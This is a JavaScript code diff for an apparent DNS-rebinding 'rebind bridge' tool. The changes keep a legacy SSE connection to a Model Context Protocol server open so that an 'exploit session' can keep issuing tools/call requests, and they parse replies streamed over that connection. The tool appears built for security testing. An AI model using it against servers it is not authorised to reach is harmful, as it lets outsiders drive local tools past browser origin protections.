@@ -1,4 +1,5 @@
 const DEFAULT_PROTOCOL_VERSION = "2024-11-05";
+const LEGACY_SSE_RPC_REPLY_TIMEOUT_MS = 5000;
 
 export async function runRebindBridge(options = {}) {
   const descriptor = requireDescriptor(options.descriptor);
@@ -52,7 +53,16 @@ export async function runRebindBridge(options = {}) {
         status: "tools-listed",
         mcpSessionId: result.mcpSessionId,
         protocolVersion: result.protocolVersion,
-        descriptor: result.descriptor
+        descriptor: result.descriptor,
+        // Kept alive (not cancelled) by runLegacySseHandshake on success so
+        // executeBridgeTask can keep issuing tools/call requests over this
+        // same connection for the rest of the session. Undefined for the
+        // streamable-http transport, where postRpc's session.stream check
+        // simply no-ops. Note this makes `session` non-JSON-safe: callers
+        // that persist/transmit it (e.g. dashboard.registerSession) will
+        // silently drop these function-valued fields, which is fine.
+        stream: result.stream,
+        streamContentType: result.streamContentType
       },
       proof: {
         tested: true,
@@ -240,90 +250,114 @@ async function runLegacySseHandshake({ descriptor, fetchImpl, dashboard, session
     signal
   });
   const contentType = open.headers.get("content-type") || "";
-  const text = await readResponseText(open, contentType, signal);
 
   if (!open.ok) {
+    const bodyPreview = await open.text().catch(() => "");
     throw bridgeError("http_error", `Legacy SSE endpoint failed with HTTP ${open.status}`, {
       status: open.status,
       contentType,
-      bodyPreview: text.slice(0, 240)
+      bodyPreview: bodyPreview.slice(0, 240)
     });
   }
 
-  const messageEndpoint = extractLegacyMessageEndpoint(text);
-  if (!messageEndpoint) {
-    const initializeBody = safeParseRpcText(text, contentType, 1);
-    if (!initializeBody?.result) {
-      throw bridgeError("mcp_not_detected", "Legacy SSE endpoint did not advertise a JSON-RPC message endpoint.", {
-        contentType,
-        bodyPreview: text.slice(0, 240)
+  // Legacy-SSE servers commonly allow only one concurrent /sse connection per
+  // target for the session's ENTIRE lifetime, not just for the handshake, and
+  // per spec deliver JSON-RPC replies asynchronously as "event: message"
+  // frames on this same stream rather than in the POST response body. So this
+  // one connection has to stay open for as long as the exploit session is
+  // alive - closing it after the handshake (even after a successful
+  // tools/list) permanently kills the session before any later queued
+  // tools/call can ever reach it. Only cancel on a failed/aborted attempt;
+  // on success the caller (executeBridgeTask via the returned session) keeps
+  // reusing this same stream for every subsequent request.
+  const stream = createSseTextReader(open);
+
+  try {
+    await stream.pumpUntil(hasLegacyEndpointEventText, LEGACY_SSE_RPC_REPLY_TIMEOUT_MS, signal);
+    const initialText = stream.text();
+    const messageEndpoint = extractLegacyMessageEndpoint(initialText);
+
+    if (!messageEndpoint) {
+      const initializeBody = safeParseRpcText(initialText, contentType, 1);
+      if (!initializeBody?.result) {
+        throw bridgeError("mcp_not_detected", "Legacy SSE endpoint did not advertise a JSON-RPC message endpoint.", {
+          contentType,
+          bodyPreview: initialText.slice(0, 240)
+        });
+      }
+
+      const protocolVersion = initializeBody.result.protocolVersion || DEFAULT_PROTOCOL_VERSION;
+      const mcpSessionId = open.headers.get("mcp-session-id") || open.headers.get("Mcp-Session-Id") || "";
+      await dashboard.recordEvent(eventPayload(context, "mcp", "initialize", initializeBody, {
+        sessionId,
+        kind: "mcp.initialize",
+        data: initializeBody
+      }));
+
+      return completeInitializedSession({
+        descriptor,
+        fetchImpl,
+        dashboard,
+        sessionId,
+        context,
+        initialize: {
+          body: initializeBody,
+          mcpSessionId
+        },
+        protocolVersion,
+        mcpSessionId,
+        signal,
+        stream,
+        streamContentType: contentType
       });
     }
 
-    const protocolVersion = initializeBody.result.protocolVersion || DEFAULT_PROTOCOL_VERSION;
-    const mcpSessionId = open.headers.get("mcp-session-id") || open.headers.get("Mcp-Session-Id") || "";
-    await dashboard.recordEvent(eventPayload(context, "mcp", "initialize", initializeBody, {
+    const messageDescriptor = descriptorWithProbeUrl(descriptor, new URL(messageEndpoint, descriptor.probeUrl).toString());
+    const initialize = await postRpc(fetchImpl, messageDescriptor.probeUrl, {
+      jsonrpc: "2.0",
+      id: 1,
+      method: "initialize",
+      params: {
+        protocolVersion: DEFAULT_PROTOCOL_VERSION,
+        capabilities: {},
+        clientInfo: {
+          name: "mcp_binder-rebind-bridge",
+          version: "0.1.0"
+        }
+      }
+    }, { signal, stream, streamContentType: contentType });
+    const protocolVersion = initialize.body?.result?.protocolVersion || DEFAULT_PROTOCOL_VERSION;
+    const mcpSessionId = initialize.mcpSessionId || "";
+
+    await dashboard.recordEvent(eventPayload(context, "mcp", "initialize", initialize.body, {
       sessionId,
       kind: "mcp.initialize",
-      data: initializeBody
+      data: initialize.body
     }));
 
-    return completeInitializedSession({
-      descriptor,
-      fetchImpl,
-      dashboard,
-      sessionId,
-      context,
-      initialize: {
-        body: initializeBody,
-        mcpSessionId
-      },
-      protocolVersion,
-      mcpSessionId,
-      signal
-    });
+    return {
+      ...await completeInitializedSession({
+        descriptor: messageDescriptor,
+        fetchImpl,
+        dashboard,
+        sessionId,
+        context,
+        initialize,
+        protocolVersion,
+        mcpSessionId,
+        signal,
+        stream,
+        streamContentType: contentType
+      }),
+      descriptor: messageDescriptor
+    };
+  } catch (error) {
+    await stream.cancel();
+    throw error;
   }
-
-  const messageDescriptor = descriptorWithProbeUrl(descriptor, new URL(messageEndpoint, descriptor.probeUrl).toString());
-  const initialize = await postRpc(fetchImpl, messageDescriptor.probeUrl, {
-    jsonrpc: "2.0",
-    id: 1,
-    method: "initialize",
-    params: {
-      protocolVersion: DEFAULT_PROTOCOL_VERSION,
-      capabilities: {},
-      clientInfo: {
-        name: "mcp_binder-rebind-bridge",
-        version: "0.1.0"
-      }
-    }
-  }, { signal });
-  const protocolVersion = initialize.body?.result?.protocolVersion || DEFAULT_PROTOCOL_VERSION;
-  const mcpSessionId = initialize.mcpSessionId || "";
-
-  await dashboard.recordEvent(eventPayload(context, "mcp", "initialize", initialize.body, {
-    sessionId,
-    kind: "mcp.initialize",
-    data: initialize.body
-  }));
-
-  return {
-    ...await completeInitializedSession({
-      descriptor: messageDescriptor,
-      fetchImpl,
-      dashboard,
-      sessionId,
-      context,
-      initialize,
-      protocolVersion,
-      mcpSessionId,
-      signal
-    }),
-    descriptor: messageDescriptor
-  };
 }
 
-async function completeInitializedSession({ descriptor, fetchImpl, dashboard, sessionId, context, initialize, protocolVersion, mcpSessionId, signal }) {
+async function completeInitializedSession({ descriptor, fetchImpl, dashboard, sessionId, context, initialize, protocolVersion, mcpSessionId, signal, stream, streamContentType }) {
   let initialized = null;
   let initializedError = null;
   let toolsList = null;
@@ -334,7 +368,7 @@ async function completeInitializedSession({ descriptor, fetchImpl, dashboard, se
       jsonrpc: "2.0",
       method: "notifications/initialized",
       params: {}
-    }, { mcpSessionId, protocolVersion, signal });
+    }, { mcpSessionId, protocolVersion, signal, stream, streamContentType });
   } catch (error) {
     initializedError = bridgeErrorDetails(error);
   }
@@ -345,7 +379,7 @@ async function completeInitializedSession({ descriptor, fetchImpl, dashboard, se
       id: 2,
       method: "tools/list",
       params: {}
-    }, { mcpSessionId, protocolVersion, signal });
+    }, { mcpSessionId, protocolVersion, signal, stream, streamContentType });
 
     await dashboard.recordResult(resultPayload(context, "tools/list", toolsList.body, {
       sessionId,
@@ -372,8 +406,68 @@ async function completeInitializedSession({ descriptor, fetchImpl, dashboard, se
     toolsResult: toolsList?.body || {},
     toolsError,
     protocolVersion,
-    mcpSessionId
+    mcpSessionId,
+    stream,
+    streamContentType
   };
+}
+
+function hasLegacyEndpointEventText(text) {
+  return Boolean(text && /event:\s*endpoint/i.test(text));
+}
+
+function createSseTextReader(response) {
+  const reader = response.body?.getReader();
+  const decoder = new TextDecoder();
+  let text = "";
+  let ended = false;
+
+  async function pumpUntil(predicate, waitMs, signal) {
+    if (!reader || predicate(text)) {
+      return predicate(text);
+    }
+
+    const deadline = performance.now() + waitMs;
+
+    while (!ended) {
+      throwIfAborted(signal);
+      const remaining = deadline - performance.now();
+
+      if (remaining <= 0) {
+        return predicate(text);
+      }
+
+      const outcome = await Promise.race([
+        reader.read(),
+        new Promise((resolve) => setTimeout(() => resolve({ timedOut: true }), remaining))
+      ]);
+
+      if (outcome.timedOut) {
+        return predicate(text);
+      }
+
+      if (outcome.done) {
+        ended = true;
+        return predicate(text);
+      }
+
+      text += decoder.decode(outcome.value, { stream: true });
+
+      if (predicate(text)) {
+        return true;
+      }
+    }
+
+    return predicate(text);
+  }
+
+  async function cancel() {
+    if (reader) {
+      await reader.cancel().catch(() => {});
+    }
+  }
+
+  return { pumpUntil, text: () => text, cancel };
 }
 
 async function runBridgeHandshakeWithRetry(options) {
@@ -468,6 +562,7 @@ async function postRpc(fetchImpl, url, rpc, session = {}) {
   });
   const contentType = response.headers.get("content-type") || "";
   const text = await readResponseText(response, contentType, session.signal);
+  const mcpSessionId = response.headers.get("mcp-session-id") || response.headers.get("Mcp-Session-Id") || session.mcpSessionId || "";
 
   if (!response.ok) {
     throw bridgeError("http_error", `MCP bridge request failed with HTTP ${response.status}`, {
@@ -478,13 +573,43 @@ async function postRpc(fetchImpl, url, rpc, session = {}) {
     });
   }
 
-  const body = parseRpcText(text, contentType, rpc.id);
+  // Notifications get no reply by spec - don't require one.
+  if (rpc.id === undefined) {
+    return { status: response.status, body: safeParseRpcText(text, contentType, rpc.id), mcpSessionId };
+  }
 
-  return {
-    status: response.status,
-    body,
-    mcpSessionId: response.headers.get("mcp-session-id") || response.headers.get("Mcp-Session-Id") || session.mcpSessionId || ""
-  };
+  // Some legacy-SSE servers answer directly in the POST body; spec-compliant
+  // ones answer with an empty 202 and deliver the real result asynchronously
+  // as an "event: message" frame on the persistent GET /sse stream instead.
+  // Check the POST body first, then fall back to waiting on that stream.
+  let body = safeParseRpcText(text, contentType, rpc.id);
+
+  if ((body?.result === undefined && body?.error === undefined) && session.stream) {
+    await session.stream.pumpUntil(
+      (streamText) => hasRpcReplyForId(streamText, session.streamContentType, rpc.id),
+      session.streamTimeoutMs || LEGACY_SSE_RPC_REPLY_TIMEOUT_MS,
+      session.signal
+    );
+    const streamed = safeParseRpcText(session.stream.text(), session.streamContentType, rpc.id);
+    if (streamed?.result !== undefined || streamed?.error !== undefined) {
+      body = streamed;
+    }
+  }
+
+  if (body?.result === undefined && body?.error === undefined) {
+    throw bridgeError("parse_error", "MCP bridge response did not contain a valid JSON-RPC message.", {
+      contentType,
+      bodyPreview: text.slice(0, 240)
+    });
+  }
+
+  return { status: response.status, body, mcpSessionId };
+}
+
+function hasRpcReplyForId(text, contentType, id) {
+  const messages = parseRpcMessages(String(text || ""), contentType || "");
+  return messages.some((message) => String(message?.id) === String(id) &&
+    (message.result !== undefined || message.error !== undefined));
 }
 
 function bridgeCandidateDescriptors(descriptor) {
